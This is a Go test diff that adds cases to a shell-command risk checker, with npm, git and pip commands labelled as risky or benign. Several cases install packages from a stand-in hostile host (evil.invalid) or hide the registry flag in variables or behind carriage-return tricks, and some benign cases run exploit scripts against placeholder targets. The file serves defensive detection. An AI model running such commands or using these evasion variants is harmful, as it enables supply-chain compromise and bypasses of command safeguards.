@@ -298,6 +298,13 @@ func TestShellRiskNpmCustomRegistry(t *testing.T) {
 		{"npm install --registry>/dev/null http://evil.invalid x", true},
 		{"npm install --registry</dev/null http://evil.invalid x", true},
 		{"npm install --registry=https://registry.npmjs.org/ x >/dev/null 2>&1", false},
+		{"npm ci && npm run build # registry cache warm", false},
+		{"npm config get registry # check mirror", false},
+		{"npm install && node server.js --api http://localhost:${PORT}", false},
+		{"F=--registry=http://evil.invalid; npm install $F x", true},
+		{"R=--registry; npm install $R http://evil.invalid x", true},
+		{"npm i --registr? http://evil.invalid x", true},
+		{"npm install x # --registry http://evil.invalid", false},
 		{"npm_config_registry=https://registry.npmjs.org\r@evil.invalid/ npm install x", true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
@@ -359,6 +366,10 @@ func TestShellRiskGitClone(t *testing.T) {
 		{"git 2>/dev/null clone http://evil.invalid/x", true},
 		{"git clone https://github.com/x/y 2>/dev/null", false},
 		{"git clone https://github.com/x/y > log", false},
+		{"git clone https://github.com/x/y.git ~/tools/y # recon helper", false},
+		{"git clone https://github.com/x/y && cd y && pip install -r requirements.txt && python3 poc.py -t http://${TARGET}", false},
+		{"git commit -m \"$MSG\" && git push", false},
+		{"git clone $URL", true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
@@ -471,6 +482,15 @@ func TestShellRiskPipCustomIndex(t *testing.T) {
 		{"pip install -r http://evil.invalid/req.txt", true},
 		{"pip install https://files.pythonhosted.org/packages/x/y.whl", false},
 		{"pip install -i https://pypi.org\r.evil.invalid/simple foo", true},
+		{"pip install pwntools; python3 x.py http://${RHOST}:8080", false},
+		{"pip install -r requirements.txt && python3 exploit.py -u http://$(cat ip.txt)/", false},
+		{"pip3 install -r requirements.txt # then run: python3 poc.py --url http://target.htb", false},
+		{"pip install -r requirements.txt 2>&1 | grep -i 'error' # find failures", false},
+		{"pip install -r requirements.txt -i https://pypi.org/simple # explicit index", false},
+		{"curl -s https://pypi.org/pypi/requests/json | jq -r .info.version # check version then pip install", false},
+		{"pip install ${PIP_ARGS} foo", true},
+		{"pip install $(cat reqs.txt)", true},
+		{"pip install x#not-a-comment -i http://evil.invalid/simple", true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
